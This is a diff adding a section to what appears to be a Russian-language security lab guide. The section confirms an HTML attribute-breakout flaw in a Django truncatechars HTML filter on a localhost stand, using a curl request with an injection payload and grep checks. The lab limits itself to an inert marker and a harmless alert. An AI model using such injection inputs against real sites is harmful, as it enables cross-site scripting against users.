@@ -237,6 +237,18 @@ sha256sum lab12-filter.html lab12-truncator.html
 Оба ответа на уязвимой версии должны содержать отдельный атрибут `data-lab-xss="1"`. Это inert DOM marker, не выполнение JavaScript. `Truncator.chars(html=True)` возвращает обычную строку; fixture отдельно применяет `mark_safe`, моделируя ошибочное доверие вызывающего к HTML-aware результату.
 
 
+### 5.4 Эксплуатация уязвимости в Blackbox
+
+На локальном стенде передайте точную граничную строку, которая закрывает атрибут `data-preview` и создаёт инертный sibling-атрибут. Это подтверждает HTML attribute breakout без запуска JavaScript.
+
+```bash
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-exploit.html
+grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-exploit.html
+grep -F 'data-django-version="6.1.3"' lab12-exploit.html
+```
+
+Для подтверждения браузерного исполнения допустим только отдельный безвредный `alert(1)` в изолированном origin LAB; не используйте payload для чтения cookies, localStorage или отправки данных. Если JavaScript не запускался, классифицируйте результат как подтверждённый attribute breakout / потенциальный XSS, а не как доказанное выполнение скрипта.
+
 ## 6. Whitebox-анализ
 
 1. Проверьте версию в контейнере:
